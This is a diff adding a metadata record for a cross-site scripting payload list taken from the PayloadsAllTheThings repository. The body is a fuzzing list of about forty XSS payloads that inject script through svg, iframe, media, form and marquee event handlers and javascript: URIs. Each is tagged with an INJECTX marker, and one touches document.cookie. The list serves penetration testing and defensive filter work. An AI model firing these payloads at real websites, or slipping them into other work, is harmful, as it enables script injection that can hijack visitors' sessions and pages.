@@ -1,0 +1,57 @@
+id: patt/XSS Injection/Intruders/xss_payloads_quick.txt
+title: Xss Payloads Quick
+category: Payloads
+tool: null
+vuln_class: XSS Injection
+tags:
+- patt
+- xss-injection
+source_repo: PayloadsAllTheThings
+source_path: XSS Injection/Intruders/xss_payloads_quick.txt
+source_url: https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/XSS%20Injection/Intruders/xss_payloads_quick.txt
+source_license: MIT
+upstream_hash: 596353b83f5d3159f20292a205e7b24fab439d859bc5770ef3cfa6a394b712b1
+ingest_hash: 63a961283fa7358ce288d5d56449ccb0e95d4131fc4783e181618afa676ff733
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  javascript:alert(1)//INJECTX
+  <svg/onload=alert(1)>//INJECTX
+  //INJECTX
+  //INJECTX
+  <a href="javascript:alert(1)" onmouseover=alert(1)>INJECTX HOVER</a>
+   onmouseover="document.cookie=true;">//INJECTX
+  alert(1)>//INJECTX
+  <h1>INJECTX</h1>
+
+  <svg><script>/<@/>alert(1)</script>//INJECTX
+  <svg/onload=alert(/INJECTX/)>
+  <iframe/onload=alert(/INJECTX/)>
+  <svg/onload=alert`INJECTX`>
+  <svg/onload=alert(/INJECTX/)>
+  <svg/onload=alert(`INJECTX`)>
+  }alert(/INJECTX/);{//
+  <h1/onclick=alert(1)>a//INJECTX
+  <svg/onload=alert(/INJECTX/)>
+  <p/onclick=alert(/INJECTX/)>a
+  <svg/onload=alert`INJECTX`>
+  <svg/onload=alert(/INJECTX/)>
+  <svg/onload=alert(`INJECTX`)>
+  <video><source onerror="javascript:alert(1)">//INJECTX
+  <video onerror="javascript:alert(1)"><source>//INJECTX
+  <audio onerror="javascript:alert(1)"><source>//INJECTX
+  <input autofocus onfocus=alert(1)>//INJECTX
+  <select autofocus onfocus=alert(1)>//INJECTX
+  <textarea autofocus onfocus=alert(1)>//INJECTX
+  <keygen autofocus onfocus=alert(1)>//INJECTX
+  <button form=test onformchange=alert(1)>//INJECTX
+  <form><button formaction="javascript:alert(1)">//INJECTX
+  <svg onload=(alert)(1) >//INJECTX
+  <script>$=1,alert($)</script>//INJECTX
+  <!--//INJECTX
+  //INJECTX
+  <marguee/onstart=alert(1)>//INJECTX
+  <script>alert(1)//INJECTX
+  <script>alert(1)<!--INJECTX
+  <marquee loop=1 width=0 onfinish=alert(1)>//INJECTX
